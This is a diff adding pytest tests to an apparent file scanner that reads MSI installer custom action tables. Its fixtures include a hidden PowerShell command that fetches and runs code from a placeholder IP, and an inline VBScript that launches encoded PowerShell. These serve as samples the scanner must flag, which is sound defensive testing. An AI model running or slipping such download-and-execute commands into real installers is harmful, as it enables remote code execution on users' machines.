@@ -65,3 +65,35 @@ def test_plain_ole_documents_are_not_installers(scanner, tmp_path):
     assert not msi.is_msi(doc)
     rep = scan(scanner, tmp_path, "letter.doc", doc)
     assert rep.children == [] and "Windows Installer package" not in [f.title for f in rep.findings]
+
+
+def test_custom_action_table_is_read():
+    from samples import build_msi_tables
+    acts = [("SetDir", 51, "INSTALLDIR", "[ProgramFilesFolder]Demo"),
+            ("Fetch", 50 | 0x400, "Cmd", 'powershell -w hidden -c "iex (iwr http://203.0.113.4/a)"')]
+    assert msi.custom_actions(build_msi_tables(acts)) == [("SetDir", 51, "INSTALLDIR", "[ProgramFilesFolder]Demo"),
+                                                           ("Fetch", 50 | 0x400, "Cmd", acts[1][3])]
+
+
+def test_risky_command_custom_action_is_high(scanner, tmp_path):
+    from samples import build_msi_tables
+    pkg = build_msi_tables([("Fetch", 34, "TARGETDIR",
+                             'powershell.exe -w hidden -c "iex (iwr http://203.0.113.4/a)"'),
+                            ("Help", 34, "TARGETDIR", "notepad.exe readme.txt")])
+    rep = scan(scanner, tmp_path, "setup.msi", pkg)
+    high = [f for f in rep.findings if f.source == "msi"]
+    assert [f.severity for f in high] == [4] and "powershell" in high[0].title
+    assert rep.verdict != "clean"
+
+
+def test_inline_script_custom_action_is_scanned(scanner, tmp_path):
+    from samples import build_msi_tables
+    script = 'Set s = CreateObject("WScript.Shell")\r\ns.Run "powershell -enc SQBFAFgA", 0\r\n'
+    rep = scan(scanner, tmp_path, "tool.msi", build_msi_tables([("Go", 38, "", script)]))
+    assert "Installer runs an inline VBScript custom action" in [f.title for f in rep.findings]
+    child = [c for c in rep.children if c.path.endswith("!CustomAction/Go.vbs")]
+    assert child and child[0].verdict != "clean"
+
+
+def test_damaged_tables_mean_no_actions():
+    assert msi.custom_actions(build_msi({"a": b"x"}, tables={"_StringPool": b"\x01"})) == []
